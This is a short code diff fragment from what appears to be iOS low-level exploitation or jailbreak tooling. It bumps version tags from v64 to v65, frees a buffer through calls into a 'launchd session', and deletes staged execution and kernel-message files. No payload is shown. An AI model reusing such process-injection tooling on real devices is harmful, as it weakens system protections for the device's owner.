-            KPXT4SetDurableStage([NSString stringWithFormat:@"v64_module_completed verdict=%@", verdict]);
+            KPXT4SetDurableStage([NSString stringWithFormat:@"v65_module_completed verdict=%@", verdict]);
             return report;
         } @finally {
             KPXT6FlushBuf(srep);
@@ -2033,18 +2053,20 @@ static NSString *KPXT6MsgbufDelta(NSString *prevSnap, NSString *curSnap) {
                     uint64_t fa[1] = { lbuf };
                     uint64_t fr = 0;
                     NSMutableString *frep = [[NSMutableString alloc] init];
-                    KPRSessionCall(&ls, freeFn, fa, 1, NULL, 0, 5000, &fr, frep, "txm64.free");
+                    KPRSessionCall(&ls, freeFn, fa, 1, NULL, 0, 5000, &fr, frep, "txm65.free");
                     KPXT6FlushBuf(frep);
                     lbuf = 0;
                 }
                 NSMutableString *srep2 = [[NSMutableString alloc] init];
-                BOOL clean = KPRSessionStop(&ls, srep2, "txm64-ld");
+                BOOL clean = KPRSessionStop(&ls, srep2, "txm65-ld");
                 lsStarted = NO;
                 KPXT4Out(report, @"launchd session stop restore: clean=%d", clean);
                 KPXT6FlushBuf(srep2);
             }
-            unlink([docsDir stringByAppendingPathComponent:@"txm64_stage_exec.bin"].fileSystemRepresentation);
-            unlink([docsDir stringByAppendingPathComponent:@"txm64_stage_prof.bin"].fileSystemRepresentation);
+            unlink([docsDir stringByAppendingPathComponent:@"txm65_stage_exec.bin"].fileSystemRepresentation);
+            unlink([docsDir stringByAppendingPathComponent:@"txm65_stage_prof.bin"].fileSystemRepresentation);
+            unlink([docsDir stringByAppendingPathComponent:@"txm65_stage_info.plist"].fileSystemRepresentation);
+            unlink([docsDir stringByAppendingPathComponent:@"txm65_kmsg.bin"].fileSystemRepresentation);
         }
     } @finally {
         KPS3EndBulkSession(bulkActive, report);
